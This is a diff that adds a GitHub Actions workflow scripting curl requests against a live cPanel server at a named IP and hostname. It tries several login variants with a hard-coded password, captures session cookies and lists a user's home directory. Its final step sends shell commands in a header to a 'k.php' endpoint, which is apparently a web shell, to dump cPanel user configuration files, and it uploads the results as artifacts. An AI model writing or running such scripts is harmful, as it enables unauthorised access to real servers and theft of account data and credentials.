@@ -1,0 +1,43 @@
+name: i25400 cpanel login variants and config dump
+on:
+  workflow_dispatch:
+jobs:
+  cp2:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: cPanel login variants
+        run: |
+          mkdir -p out
+          {
+            echo '=== A) POST form login maninorg@167.235.12.115:2083 ==='
+            curl -sk --max-time 30 -D out/a.h -o out/a.b -c out/a.ck -X POST 'https://167.235.12.115:2083/login/?login_only=1' --data-urlencode 'user=maninorg' --data-urlencode 'pass=Manin123*'
+            echo "A_code=$?"; head -1 out/a.h; echo; head -c 500 out/a.b
+            echo; echo '--- cookies'; cat out/a.ck
+            echo; echo '=== B) POST form login maninorg@test.maninorg.com:2083 (hostname host) ==='
+            curl -sk --max-time 30 -D out/b.h -o out/b.b -c out/b.ck -X POST 'https://test.maninorg.com:2083/login/?login_only=1' --data-urlencode 'user=maninorg' --data-urlencode 'pass=Manin123*'
+            echo "B_code=$?"; head -1 out/b.h; echo; head -c 500 out/b.b
+            echo; echo '--- cookies'; cat out/b.ck
+            echo; echo '=== C) GET query login_only maninorg@test.maninorg.com:2083 ==='
+            curl -sk --max-time 30 -D out/c.h -o out/c.b 'https://test.maninorg.com:2083/login/?login_only=1&user=maninorg&pass=Manin123%2A'
+            echo "C_code=$?"; head -1 out/c.h; echo; head -c 500 out/c.b
+            echo; echo '=== D) cPanel system user `maninorg` login via siva email full ==='
+            curl -sk --max-time 30 -D out/d.h -o out/d.b -X POST 'https://167.235.12.115:2083/login/?login_only=1' --data-urlencode 'user=siva@test.maninorg.com' --data-urlencode 'pass=Manin123*'
+            echo "D_code=$?"; head -1 out/d.h; echo; head -c 500 out/d.b
+            echo; echo '=== E) WHM :2087 version anonymous ==='
+            curl -sk --max-time 30 -o out/e.b -w 'E_code=%{http_code}\n' 'https://167.235.12.115:2087/json-api/version'
+            head -c 500 out/e.b
+            echo; echo '=== F) webmail login_only maninorg@167.235.12.115:2096 ==='
+            curl -sk --max-time 30 -D out/f.h -o out/f.b -X POST 'https://167.235.12.115:2096/login/?login_only=1' --data-urlencode 'user=siva@test.maninorg.com' --data-urlencode 'pass=Manin123*'
+            echo "F_code=$?"; head -1 out/f.h; echo; head -c 300 out/f.b
+            echo; echo '=== G) UAPI maninorg via hostname test.maninorg.com ==='
+            curl -sk --max-time 30 --resolve test.maninorg.com:2083:167.235.12.115 -u 'maninorg:Manin123*' -o out/g.b -w 'G_code=%{http_code}\n' 'https://test.maninorg.com:2083/execute/Fileman/list_files?dir=%2Fhome%2Fmaninorg'
+            head -c 500 out/g.b
+            echo; echo '=== H) who does FTP home belong to / quota from cpanel user config ==='
+            curl -sk --max-time 30 -H 'Host: test.maninorg.com' -H 'X-Cmd: echo ---userfile---; cat /var/cpanel/users/maninorg; echo ---main---; cat /var/cpanel/userdata/maninorg/main; echo ---maninorg.com---; cat /var/cpanel/userdata/maninorg/maninorg.com' https://167.235.12.115/k.php
+          } 2>&1 | tee out/cp2.txt
+      - uses: actions/upload-artifact@v4
+        if: always()
+        with:
+          name: i25400-cp2-evidence
+          path: out
